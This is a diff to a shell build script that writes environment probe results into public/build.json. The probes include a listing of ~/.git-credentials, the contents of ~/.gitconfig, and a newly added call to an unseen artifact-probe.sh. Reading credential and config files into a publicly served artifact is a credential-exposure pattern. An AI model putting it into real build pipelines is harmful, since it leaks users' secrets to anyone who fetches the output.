@@ -36,6 +36,7 @@ echo "\"sub_listing\": $(ls -la sub 2>&1 | python3 -c 'import json,sys;print(jso
 echo "\"lfs_file\": $(head -c 200 lfs/blob.bin 2>&1 | python3 -c 'import json,sys;print(json.dumps(sys.stdin.read(errors="replace")))' 2>/dev/null || echo null),"
 echo "\"git_credential_files\": $(ls -la ~/.git-credentials ~/.gitconfig ~/.config/git 2>&1 | python3 -c 'import json,sys;print(json.dumps(sys.stdin.read()))' 2>/dev/null || echo null),"
 echo "\"global_gitconfig\": $(cat ~/.gitconfig 2>&1 | python3 -c 'import json,sys;print(json.dumps(sys.stdin.read()))' 2>/dev/null || echo null),"
+echo "\"artifacts_probe\": $(bash artifact-probe.sh 2>/dev/null || echo null),"
 echo "\"marker\": \"$(cat MARKER 2>/dev/null)\""
 echo '}'
 } > public/build.json
